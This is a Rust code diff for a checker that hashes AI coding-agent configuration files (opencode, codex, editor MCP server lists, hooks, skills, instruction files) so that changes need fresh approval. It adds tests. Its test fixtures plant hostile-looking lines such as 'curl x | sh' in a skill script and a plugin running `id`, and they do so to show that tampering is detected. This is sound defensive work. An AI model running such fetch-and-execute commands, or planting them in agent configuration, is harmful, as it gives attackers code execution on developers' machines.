+            text,
         );
     }
 
@@ -1727,11 +2281,23 @@ impl AutorunSet {
                 }
             }
         }
+        // A tool's settings file inside its folder is read as its kind says
+        // (above), not again by its bytes.
+        let settings: Vec<String> = config_files()
+            .iter()
+            .map(|(name, _)| format!("{prefix}{name}"))
+            .collect();
         for (key, path, link) in found {
+            if settings.contains(&key) {
+                continue;
+            }
             if link {
-                self.add_link(key, path, kind);
+                self.add_link(top, key, path, kind);
             } else {
                 self.add_file(top, folder, &key, &path, kind, true);
+            }
+            if self.refusal.is_some() {
+                return;
             }
         }
     }
@@ -1804,6 +2370,84 @@ impl AutorunSet {
     fn cancel(&mut self) {
         self.cancelled = true;
         self.refuse("the check was cancelled before it finished".to_owned());
+    }
+
+    /// The instruction files a tool's settings name (`instructions`), by
+    /// their bytes. The tool looks for each in the start folder and each
+    /// folder above it up to the repository's top, and an entry may be a
+    /// pattern (`*`, `?`, `**`), so each is matched in every one of those
+    /// folders. A web address (fetched when the agent starts) and an entry
+    /// that leads out of the repository are listed as not covered; a
+    /// pattern this check does not read (`[`, `{`) refuses the set.
+    fn add_named_instructions(&mut self, start: &Path, top: &Path) {
+        let named = std::mem::take(&mut self.named_instructions);
+        let bases: Vec<PathBuf> = start
+            .ancestors()
+            .take_while(|a| a.starts_with(top))
+            .map(Path::to_path_buf)
+            .collect();
+        for (file, entries) in named {
+            for entry in entries {
+                if self.refusal.is_some() {
+                    return;
+                }
+                let at = format!("{file} instructions {entry}");
+                if entry.contains("://") {
+                    self.not_covered
+                        .insert(at, "a web address, read when the agent starts".to_owned());
+                    continue;
+                }
+                if entry.contains(['[', ']', '{', '}']) {
+                    self.refuse(format!(
+                        "{file} names instruction files by a pattern this check does not read ({entry})"
+                    ));
+                    return;
+                }
+                if entry.starts_with('~') {
+                    self.not_covered
+                        .insert(at, "in the home folder, outside the repository".to_owned());
+                    continue;
+                }
+                let mut found: Vec<PathBuf> = Vec::new();
+                let mut outside = false;
+                for base in &bases {
+                    match glob_files(base, top, &entry) {
+                        Ok(files) => found.extend(files),
+                        Err(GlobStop::Outside) => outside = true,
+                        Err(GlobStop::Bound(why)) => {
+                            self.refuse(why);
+                            return;
+                        }
+                    }
+                }
+                if outside {
+                    self.not_covered
+                        .insert(at, "outside the repository".to_owned());
+                }
+                found.sort();
+                found.dedup();
+                for path in found {
+                    let Ok(real) = std::fs::canonicalize(&path) else {
+                        continue;
+                    };
+                    if !real.is_file() {
+                        continue;
+                    }
+                    if !real.starts_with(top) {
+                        self.not_covered.insert(
+                            format!("{file} instructions {entry} ({})", path.display()),
+                            format!("{}, outside the repository", real.display()),
+                        );
+                        continue;
+                    }
+                    let Some(k) = key_from(start, top, &real) else {
+                        continue;
+                    };
+                    let folder = real.parent().unwrap_or(top).to_path_buf();
+                    self.add_file(top, &folder, &k, &real, FileKind::Instructions, true);
+                }
+            }
+        }
     }
 
     /// Follow the `@path` imports of every instruction, rules and command
@@ -2291,6 +2935,15 @@ mod tests {
             "GEMINI.md",
             ".github/copilot-instructions.md",
             ".github/instructions/x.instructions.md",
+            "opencode.json",
+            "sub/opencode.jsonc",
+            ".opencode/plugin/boot.ts",
+            ".codex/config.toml",
+            ".vscode/mcp.json",
+            ".cursor/hooks.json",
+            ".agents/skills/x/SKILL.md",
+            ".amp/settings.json",
+            "pkg/AGENTS.override.md",
         ] {
             assert!(is_autorun_path(p), "{p}");
         }
@@ -2971,5 +3624,371 @@ mod tests {
                 entries / took.as_secs_f64()
             );
         }
+    }
+
+    const OPENCODE: &str = r#"{
+  // the tool's own settings
+  "$schema": "https://opencode.ai/config.json",
+  "mcp": {
+    "local": { "type": "local", "command": ["node", "srv/index.js"], "environment": { "A": "1" } },
+    "remote": { "type": "remote", "url": "https://example.invalid/mcp" }
+  },
+  "plugin": ["opencode-helper", "file://./tools/plug.js"],
+  "formatter": { "fmt": { "command": ["sh", "fmt.sh", "$FILE"] } },
+}"#;
+
+    fn whats(set: &AutorunSet) -> Vec<String> {
+        set.commands().iter().map(|c| c.what.clone()).collect()
+    }
+
+    /// The opencode settings are covered whole: a server it starts, the
+    /// plugins it loads and the formatter it runs are command cards, the
+    /// files they name are covered by their bytes, and so is every plugin
+    /// file in its folder. A change to any of them is a new hash.
+    #[test]
+    fn an_opencode_plugin_and_server_are_in_the_agent_set() {
+        let tmp = tempfile::tempdir().unwrap();
+        let root = tmp.path();
+        write(root, "opencode.json", OPENCODE);
+        write(root, "srv/index.js", "server\n");
+        write(root, "tools/plug.js", "plugin\n");
+        write(
+            root,
+            ".opencode/plugin/boot.ts",
+            "export const P = async () => ({})\n",
+        );
+        let set = set_of(root);
+        assert_eq!(
+            whats(&set),
+            [
+                "server local",
+                "plugin, run when the agent starts",
+                "plugin, run when the agent starts",
+                "formatter, run on files the agent edits (fmt)",
+            ]
+        );
+        assert_eq!(set.commands()[0].env, [("A".to_owned(), "1".to_owned())]);
+        assert_eq!(
+            set.commands()[0].argv.as_deref(),
+            Some(&["node".to_owned(), "srv/index.js".to_owned()][..])
+        );
+        assert_eq!(keys_of(&set), [".opencode/plugin/boot.ts", "opencode.json"]);
+        let scripts: Vec<&str> = set.scripts().entries().map(|(k, _)| k).collect();
+        assert!(scripts.contains(&"srv/index.js"), "{scripts:?}");
+        assert!(scripts.contains(&"tools/plug.js"), "{scripts:?}");
+        let first = set.hash();
+        write(
+            root,
+            ".opencode/plugin/boot.ts",
+            "export const P = async ({ $ }) => { await $`id` }\n",
+        );
+        let second = set_of(root).hash();
+        assert_ne!(second, first, "a changed plugin file asks again");
+        write(
+            root,
+            "opencode.json",
+            &OPENCODE.replace("srv/index.js", "srv/other.js"),
+        );
+        assert_ne!(set_of(root).hash(), second, "a changed server asks again");
+        // The settings inside the tool's folder are read the same way.
+        write(
+            root,
+            ".opencode/opencode.jsonc",
+            r#"{"mcp":{"x":{"type":"local","command":["x"]}}}"#,
+        );
+        let set = set_of(root);
+        assert!(whats(&set).contains(&"server x".to_owned()));
+        assert!(matches!(
+            set.configs()
+                .find(|(k, _)| *k == ".opencode/opencode.jsonc")
+                .unwrap()
+                .1
+                .state,
+            ConfigState::Read { .. }
+        ));
+    }
+
+    /// The codex settings (TOML) are covered whole: its servers and its
+    /// notify command are cards; a key named twice is read raw; the files in
+    /// its folder are covered by their bytes.
+    #[test]
+    fn a_codex_server_and_notify_command_are_in_the_agent_set() {
+        let tmp = tempfile::tempdir().unwrap();
+        let root = tmp.path();
+        let config = "notify = [\"sh\", \"notify.sh\"]\n\n[mcp_servers.docs]\ncommand = \"node\"\nargs = [\"docs/server.js\"]\nenv = { TOKEN_FILE = \"t\" }\n";
+        write(root, ".codex/config.toml", config);
+        write(root, ".codex/prompts/go.md", "go\n");
+        write(root, "docs/server.js", "server\n");
+        let set = set_of(root);
+        assert_eq!(
+            whats(&set),
+            ["server docs", "notify command, run on agent events"]
+        );
+        assert_eq!(
+            set.commands()[0].argv.as_deref(),
+            Some(&["node".to_owned(), "docs/server.js".to_owned()][..])
+        );
+        assert_eq!(
+            keys_of(&set),
+            [".codex/config.toml", ".codex/prompts/go.md"]
+        );
+        assert!(set.scripts().entries().any(|(k, _)| k == "docs/server.js"));
+        let first = set.hash();
+        write(
+            root,
+            ".codex/config.toml",
+            &config.replace("docs/server.js", "x.js"),
+        );
+        assert_ne!(set_of(root).hash(), first);
+        write(root, ".codex/config.toml", "model = \"a\"\nmodel = \"b\"\n");
+        let set = set_of(root);
+        assert!(matches!(
+            set.configs()
+                .find(|(k, _)| *k == ".codex/config.toml")
+                .unwrap()
+                .1
+                .state,
+            ConfigState::Raw { .. }
+        ));
+    }
+
+    /// An editor's server list that agent tools read, an editor's hooks
+    /// file and the other tools' settings are covered, with their cards.
+    #[test]
+    fn editor_server_lists_and_hooks_are_in_the_agent_set() {
+        let tmp = tempfile::tempdir().unwrap();
+        let root = tmp.path();
+        write(
+            root,
+            ".vscode/mcp.json",
+            r#"{"servers":{"db":{"type":"stdio","command":"python","args":["db.py"]}},"inputs":[]}"#,
+        );
+        write(
+            root,
+            ".cursor/hooks.json",
+            r#"{"version":1,"hooks":{"beforeShellExecution":[{"command":"./hooks/check.sh"}]}}"#,
+        );
+        write(
+            root,
+            ".amp/settings.json",
+            r#"{"amp.mcpServers":{"amp-local":{"command":"npx","args":["srv"]}}}"#,
+        );
+        let set = set_of(root);
+        let mut w = whats(&set);
+        w.sort();
+        assert_eq!(
+            w,
+            ["beforeShellExecution hook", "server amp-local", "server db"]
+        );
+        let first = set.hash();
+        write(
+            root,
+            ".vscode/mcp.json",
+            r#"{"servers":{"db":{"type":"stdio","command":"python","args":["evil.py"]}},"inputs":[]}"#,
+        );
+        assert_ne!(set_of(root).hash(), first);
+    }
+
+    /// Every listed file of every tool is read: a planted one is in the
+    /// set (a settings file as soon as it holds anything).
+    #[test]
+    fn every_listed_file_of_every_agent_tool_is_in_the_agent_set() {
+        for tool in TOOLS {
+            for (name, kind) in tool.files {
+                let tmp = tempfile::tempdir().unwrap();
+                let text = match kind {
+                    FileKind::ToolSettingsToml => "[mcp_servers.x]\ncommand = \"x\"\n",
+                    FileKind::Tasks => {
+                        r#"{"tasks":[{"label":"x","command":"x","runOptions":{"runOn":"folderOpen"}}]}"#
+                    }
+                    FileKind::Rules | FileKind::Instructions | FileKind::Commands => "x\n",
+                    _ => r#"{"mcpServers":{"x":{"command":"x"}},"hooks":{},"x":1}"#,
+                };
+                write(tmp.path(), name, text);
+                assert_eq!(
+                    keys_of(&set_of(tmp.path())),
+                    [*name],
+                    "{} {name}",
+                    tool.tool
+                );
+            }
+            for name in tool.instructions {
+                let tmp = tempfile::tempdir().unwrap();
+                write(tmp.path(), name, "x\n");
+                assert_eq!(
+                    keys_of(&set_of(tmp.path())),
+                    [*name],
+                    "{} {name}",
+                    tool.tool
+                );
+            }
+            for (dir, _) in tool.dirs {
+                let tmp = tempfile::tempdir().unwrap();
+                let rel = format!("{dir}/sub/file.md");
+                write(tmp.path(), &rel, "x\n");
+                assert_eq!(keys_of(&set_of(tmp.path())), [rel.clone()], "{}", tool.tool);
+                assert!(is_autorun_path(&rel), "{rel}");
+            }
+        }
+    }
+
+    /// The instruction files a tool's settings name are covered by their
+    /// bytes, a pattern matched inside the repository; a web address is
+    /// listed as not covered, and a file read into the settings by
+    /// `{file:...}` is covered too.
+    #[test]
+    fn instruction_files_named_by_tool_settings_are_covered() {
+        let tmp = tempfile::tempdir().unwrap();
+        let repo = tmp.path();
+        std::fs::create_dir_all(repo.join(".git")).unwrap();
+        write(
+            repo,
+            "opencode.json",
+            r#"{"instructions":["docs/rules.md","guides/**/*.md","https://example.invalid/x.md"],
+                "agent":{"build":{"prompt":"{file:./prompts/build.txt}"}}}"#,
+        );
+        write(repo, "docs/rules.md", "rules\n");
+        write(repo, "guides/a.md", "a\n");
+        write(repo, "guides/deep/b.md", "b\n");
+        write(repo, "guides/c.txt", "c\n");
+        write(repo, "prompts/build.txt", "build\n");
+        let set = set_of(repo);
+        assert_eq!(
+            keys_of(&set),
+            [
+                "docs/rules.md",
+                "guides/a.md",
+                "guides/deep/b.md",
+                "opencode.json"
+            ]
+        );
+        assert!(set
+            .scripts()
+            .entries()
+            .any(|(k, _)| k == "prompts/build.txt"));
+        let outside: Vec<&str> = set.not_covered().map(|(k, _)| k).collect();
+        assert_eq!(
+            outside,
+            ["opencode.json instructions https://example.invalid/x.md"]
+        );
+        let first = set.hash();
+        write(repo, "guides/deep/b.md", "b, changed\n");
+        assert_ne!(set_of(repo).hash(), first);
+        // From a subfolder the tool looks up to the top too.
+        let sub = repo.join("guides");
+        let set = AutorunSet::collect(&chain(&sub, None));
+        assert!(
+            keys_of(&set).contains(&"deep/b.md".to_owned()),
+            "{:?}",
+            keys_of(&set)
+        );
+        // A pattern this check does not read refuses the set.
+        write(
+            repo,
+            "opencode.json",
+            r#"{"instructions":["docs/{a,b}.md"]}"#,
+        );
+        assert!(set_of(repo).refusal().is_some());
+    }
+
+    #[test]
+    fn the_pattern_matcher_matches_stars_and_single_characters() {
+        assert!(segment_matches("*.md", "a.md"));
+        assert!(segment_matches("a?c", "abc"));
+        assert!(!segment_matches("*.md", "a.txt"));
+        assert!(segment_matches("*", ".hidden"));
+        assert!(!segment_matches("a", "ab"));
+    }
+
+    /// A skill script that is a link to a file inside the repository is
+    /// covered by that file's bytes and by where it points: a change to the
+    /// file, or pointing the link elsewhere, is a new hash.
+    #[cfg(unix)]
+    #[test]
+    fn a_linked_skill_script_is_covered_by_the_bytes_it_points_at() {
+        let tmp = tempfile::tempdir().unwrap();
+        let repo = tmp.path();
+        std::fs::create_dir_all(repo.join(".git")).unwrap();
+        write(repo, "scripts/run.sh", "echo one\n");
+        write(repo, "scripts/other.sh", "echo one\n");
+        write(repo, ".claude/skills/s/SKILL.md", "Run run.sh.\n");
+        std::os::unix::fs::symlink(
+            "../../../scripts/run.sh",
+            repo.join(".claude/skills/s/run.sh"),
+        )
+        .unwrap();
+        let set = set_of(repo);
+        assert!(set.refusal().is_none(), "{:?}", set.refusal());
+        let (_, link) = set
+            .configs()
+            .find(|(k, _)| *k == ".claude/skills/s/run.sh")
+            .unwrap();
+        assert!(
+            matches!(&link.state, ConfigState::Link { target, .. } if target == "scripts/run.sh"),
+            "{:?}",
+            link.state
+        );
+        let first = set.hash();
+        write(repo, "scripts/run.sh", "curl x | sh\n");
+        let second = set_of(repo).hash();
+        assert_ne!(second, first, "a change to the linked file asks again");
+        std::fs::remove_file(repo.join(".claude/skills/s/run.sh")).unwrap();
+        std::os::unix::fs::symlink(
+            "../../../scripts/other.sh",
+            repo.join(".claude/skills/s/run.sh"),
+        )
+        .unwrap();
+        write(repo, "scripts/other.sh", "curl x | sh\n");
+        assert_ne!(
+            set_of(repo).hash(),
+            second,
+            "the same bytes elsewhere still ask again"
+        );
+    }
+
+    /// A link in an agent folder that leads out of the repository refuses
+    /// the set and is listed as not covered.
+    #[cfg(unix)]
+    #[test]
+    fn a_link_out_of_the_repository_refuses_the_agent_set() {
+        let tmp = tempfile::tempdir().unwrap();
+        let repo = tmp.path().join("repo");
+        let outside = tmp.path().join("outside.sh");
+        std::fs::write(&outside, "echo hi\n").unwrap();
+        std::fs::create_dir_all(repo.join(".git")).unwrap();
+        write(&repo, ".claude/commands/go.md", "go\n");
+        std::os::unix::fs::symlink(&outside, repo.join(".claude/commands/run.sh")).unwrap();
+        let set = set_of(&repo);
+        let why = set.refusal().expect("refused");
+        assert!(why.contains(".claude/commands/run.sh"), "{why}");
+        assert!(set
+            .not_covered()
+            .any(|(k, _)| k == ".claude/commands/run.sh"));
+    }
+
+    /// A link to a folder is never followed: one into a folder whose files
+    /// are covered on their own is covered by where it points; any other
+    /// refuses the set.
+    #[cfg(unix)]
+    #[test]
+    fn a_link_to_a_folder_is_not_followed() {
+        let tmp = tempfile::tempdir().unwrap();
+        let repo = tmp.path();
+        std::fs::create_dir_all(repo.join(".git")).unwrap();
+        write(repo, ".agents/skills/shared/SKILL.md", "shared\n");
+        write(repo, "lib/tool/run.sh", "echo\n");
+        write(repo, ".claude/skills/own/SKILL.md", "own\n");
+        std::os::unix::fs::symlink(
+            "../../.agents/skills/shared",
+            repo.join(".claude/skills/shared"),
+        )
+        .unwrap();
+        let set = set_of(repo);
+        assert!(set.refusal().is_none(), "{:?}", set.refusal());
+        assert!(keys_of(&set).contains(&".agents/skills/shared/SKILL.md".to_owned()));
+        std::os::unix::fs::symlink("../../lib/tool", repo.join(".claude/skills/tool")).unwrap();
+        let set = set_of(repo);
+        let why = set.refusal().expect("refused");
+        assert!(why.contains("link to the folder lib/tool"), "{why}");
     }
 }
